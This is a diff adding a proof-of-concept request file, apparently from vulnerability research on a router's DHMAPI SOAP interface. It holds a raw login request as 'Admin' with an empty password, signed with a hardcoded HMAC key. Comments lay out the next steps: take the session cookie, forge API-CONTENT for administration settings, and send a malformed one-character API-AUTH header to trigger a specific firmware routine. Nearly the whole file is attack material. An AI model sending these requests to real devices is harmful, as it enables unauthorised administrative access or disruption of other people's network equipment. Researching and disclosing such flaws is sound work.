@@ -1,0 +1,24 @@
+﻿POST /DHMAPI/ HTTP/1.1
+Host: 192.168.0.1
+Content-Type: text/xml; charset=utf-8
+Accept: */*
+API-ACTION: Login
+API-AUTH: <HMAC-SHA256("withoutloginkey", timestamp + "Login") uppercase> <timestamp>
+API-CONTENT: null
+X-Requested-With: XMLHttpRequest
+Connection: close
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><Login><Action>request</Action><Username>Admin</Username><LoginPassword></LoginPassword><Captcha></Captcha></Login></soap:Body></soap:Envelope>
+
+# The timestamp is int(time.time()*1000) % 2000000000000, as used by the
+# device's own web page. The browser-captured request is in
+# evidence/m32-browser-capture-auth-reverse-20261225.json.
+#
+# Successful response (same protocol):
+# HTTP/1.1 200 OK
+# <LoginResponse><LoginResult>OK</LoginResult><Challenge>...</Challenge>
+# <Cookie>...</Cookie><PublicKey>...</PublicKey>...</LoginResponse>
+#
+# After obtaining Cookie, GetDeviceSettings returns encrypted API-Content;
+# the local helper then forges API-CONTENT for GetAdministrationSettings and
+# sends API-AUTH: <one hex character> <timestamp> to trigger sub_423160.
